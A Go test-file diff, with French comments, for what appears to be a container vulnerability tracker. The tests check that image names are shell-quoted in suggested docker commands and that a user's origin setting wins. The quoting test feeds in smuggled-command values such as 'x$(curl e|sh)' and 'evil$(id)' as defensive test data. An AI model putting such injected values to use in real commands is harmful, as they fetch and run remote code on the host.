@@ -209,3 +209,46 @@ func TestImageBuiltNextDoorJoinsTheRepoRebuild(t *testing.T) {
 		t.Errorf("étapes : %s", s)
 	}
 }
+
+// Les noms venus des cibles sont protégés dans les commandes à copier : jamais d'expansion du shell.
+func TestCommandsQuoteTargetNames(t *testing.T) {
+	for in, want := range map[string]string{
+		"postiz-andy:andy":     "postiz-andy:andy",
+		"ghcr.io/x/y:1@sha256": "ghcr.io/x/y:1@sha256",
+		"x$(curl e|sh):1":      `'x$(curl e|sh):1'`,
+		"it's":                 `'it'\''s'`,
+		"-rf":                  "'-rf'",
+		"":                     "''",
+	} {
+		if got := shellRef(in); got != want {
+			t.Errorf("%q : %q, attendu %q", in, got, want)
+		}
+	}
+	a := onlyImage(t, imagePlan(t, "evil$(id):1", "", "",
+		[]LatestVersion{{Kind: "image", Name: "evil$(id)", Current: "1", Latest: NotPublished}}))
+	if a.Command != "docker build --pull --no-cache -t 'evil$(id):1' ." {
+		t.Errorf("commande : %q", a.Command)
+	}
+}
+
+// Une application issue d'un dépôt que l'utilisateur a réglée sur « utilisé tel quel » ne
+// transmet pas son dépôt aux cibles qui utilisent son image.
+func TestBuilderSetAsUsedPassesNothing(t *testing.T) {
+	ctx := context.Background()
+	st := openTest(t)
+	must(t, st.ReplacePackages(ctx, "image:postiz", []Pkg{{Ecosystem: "Debian:12", Name: "openssl", Version: "3.0.1", Location: "var/lib/dpkg/status"}}, ""))
+	must(t, st.SyncTargets(ctx, "vps1", []Target{
+		{ID: "vps1/container:builder", Kind: "container", Name: "b", Image: "postiz-andy:andy", Source: "image:postiz", CoolifyGit: "CinquinAndy/postiz andy"},
+		{ID: "vps1/container:postiz", Kind: "container", Name: "postiz", Image: "postiz-andy:andy", Source: "image:postiz"},
+	}, ""))
+	must(t, st.UpsertVuln(ctx, Vuln{ID: "DEBIAN-1", Severity: "HIGH", Score: 7.5}))
+	must(t, st.SetPackageVulns(ctx, PkgKey{"Debian:12", "openssl", "3.0.1"}, []PkgVuln{{VulnID: "DEBIAN-1", Fixed: "3.0.2"}}))
+	must(t, st.SetOrigin(ctx, "vps1/container:builder", OriginUsed))
+	fs, err := st.Findings(ctx, FindingFilter{})
+	must(t, err)
+	for _, f := range fs {
+		if f.TargetID == "vps1/container:postiz" && (f.Origin != OriginUsed || f.BuiltFrom != "") {
+			t.Errorf("le réglage de l'utilisateur doit primer : %+v", f.FindingTarget)
+		}
+	}
+}
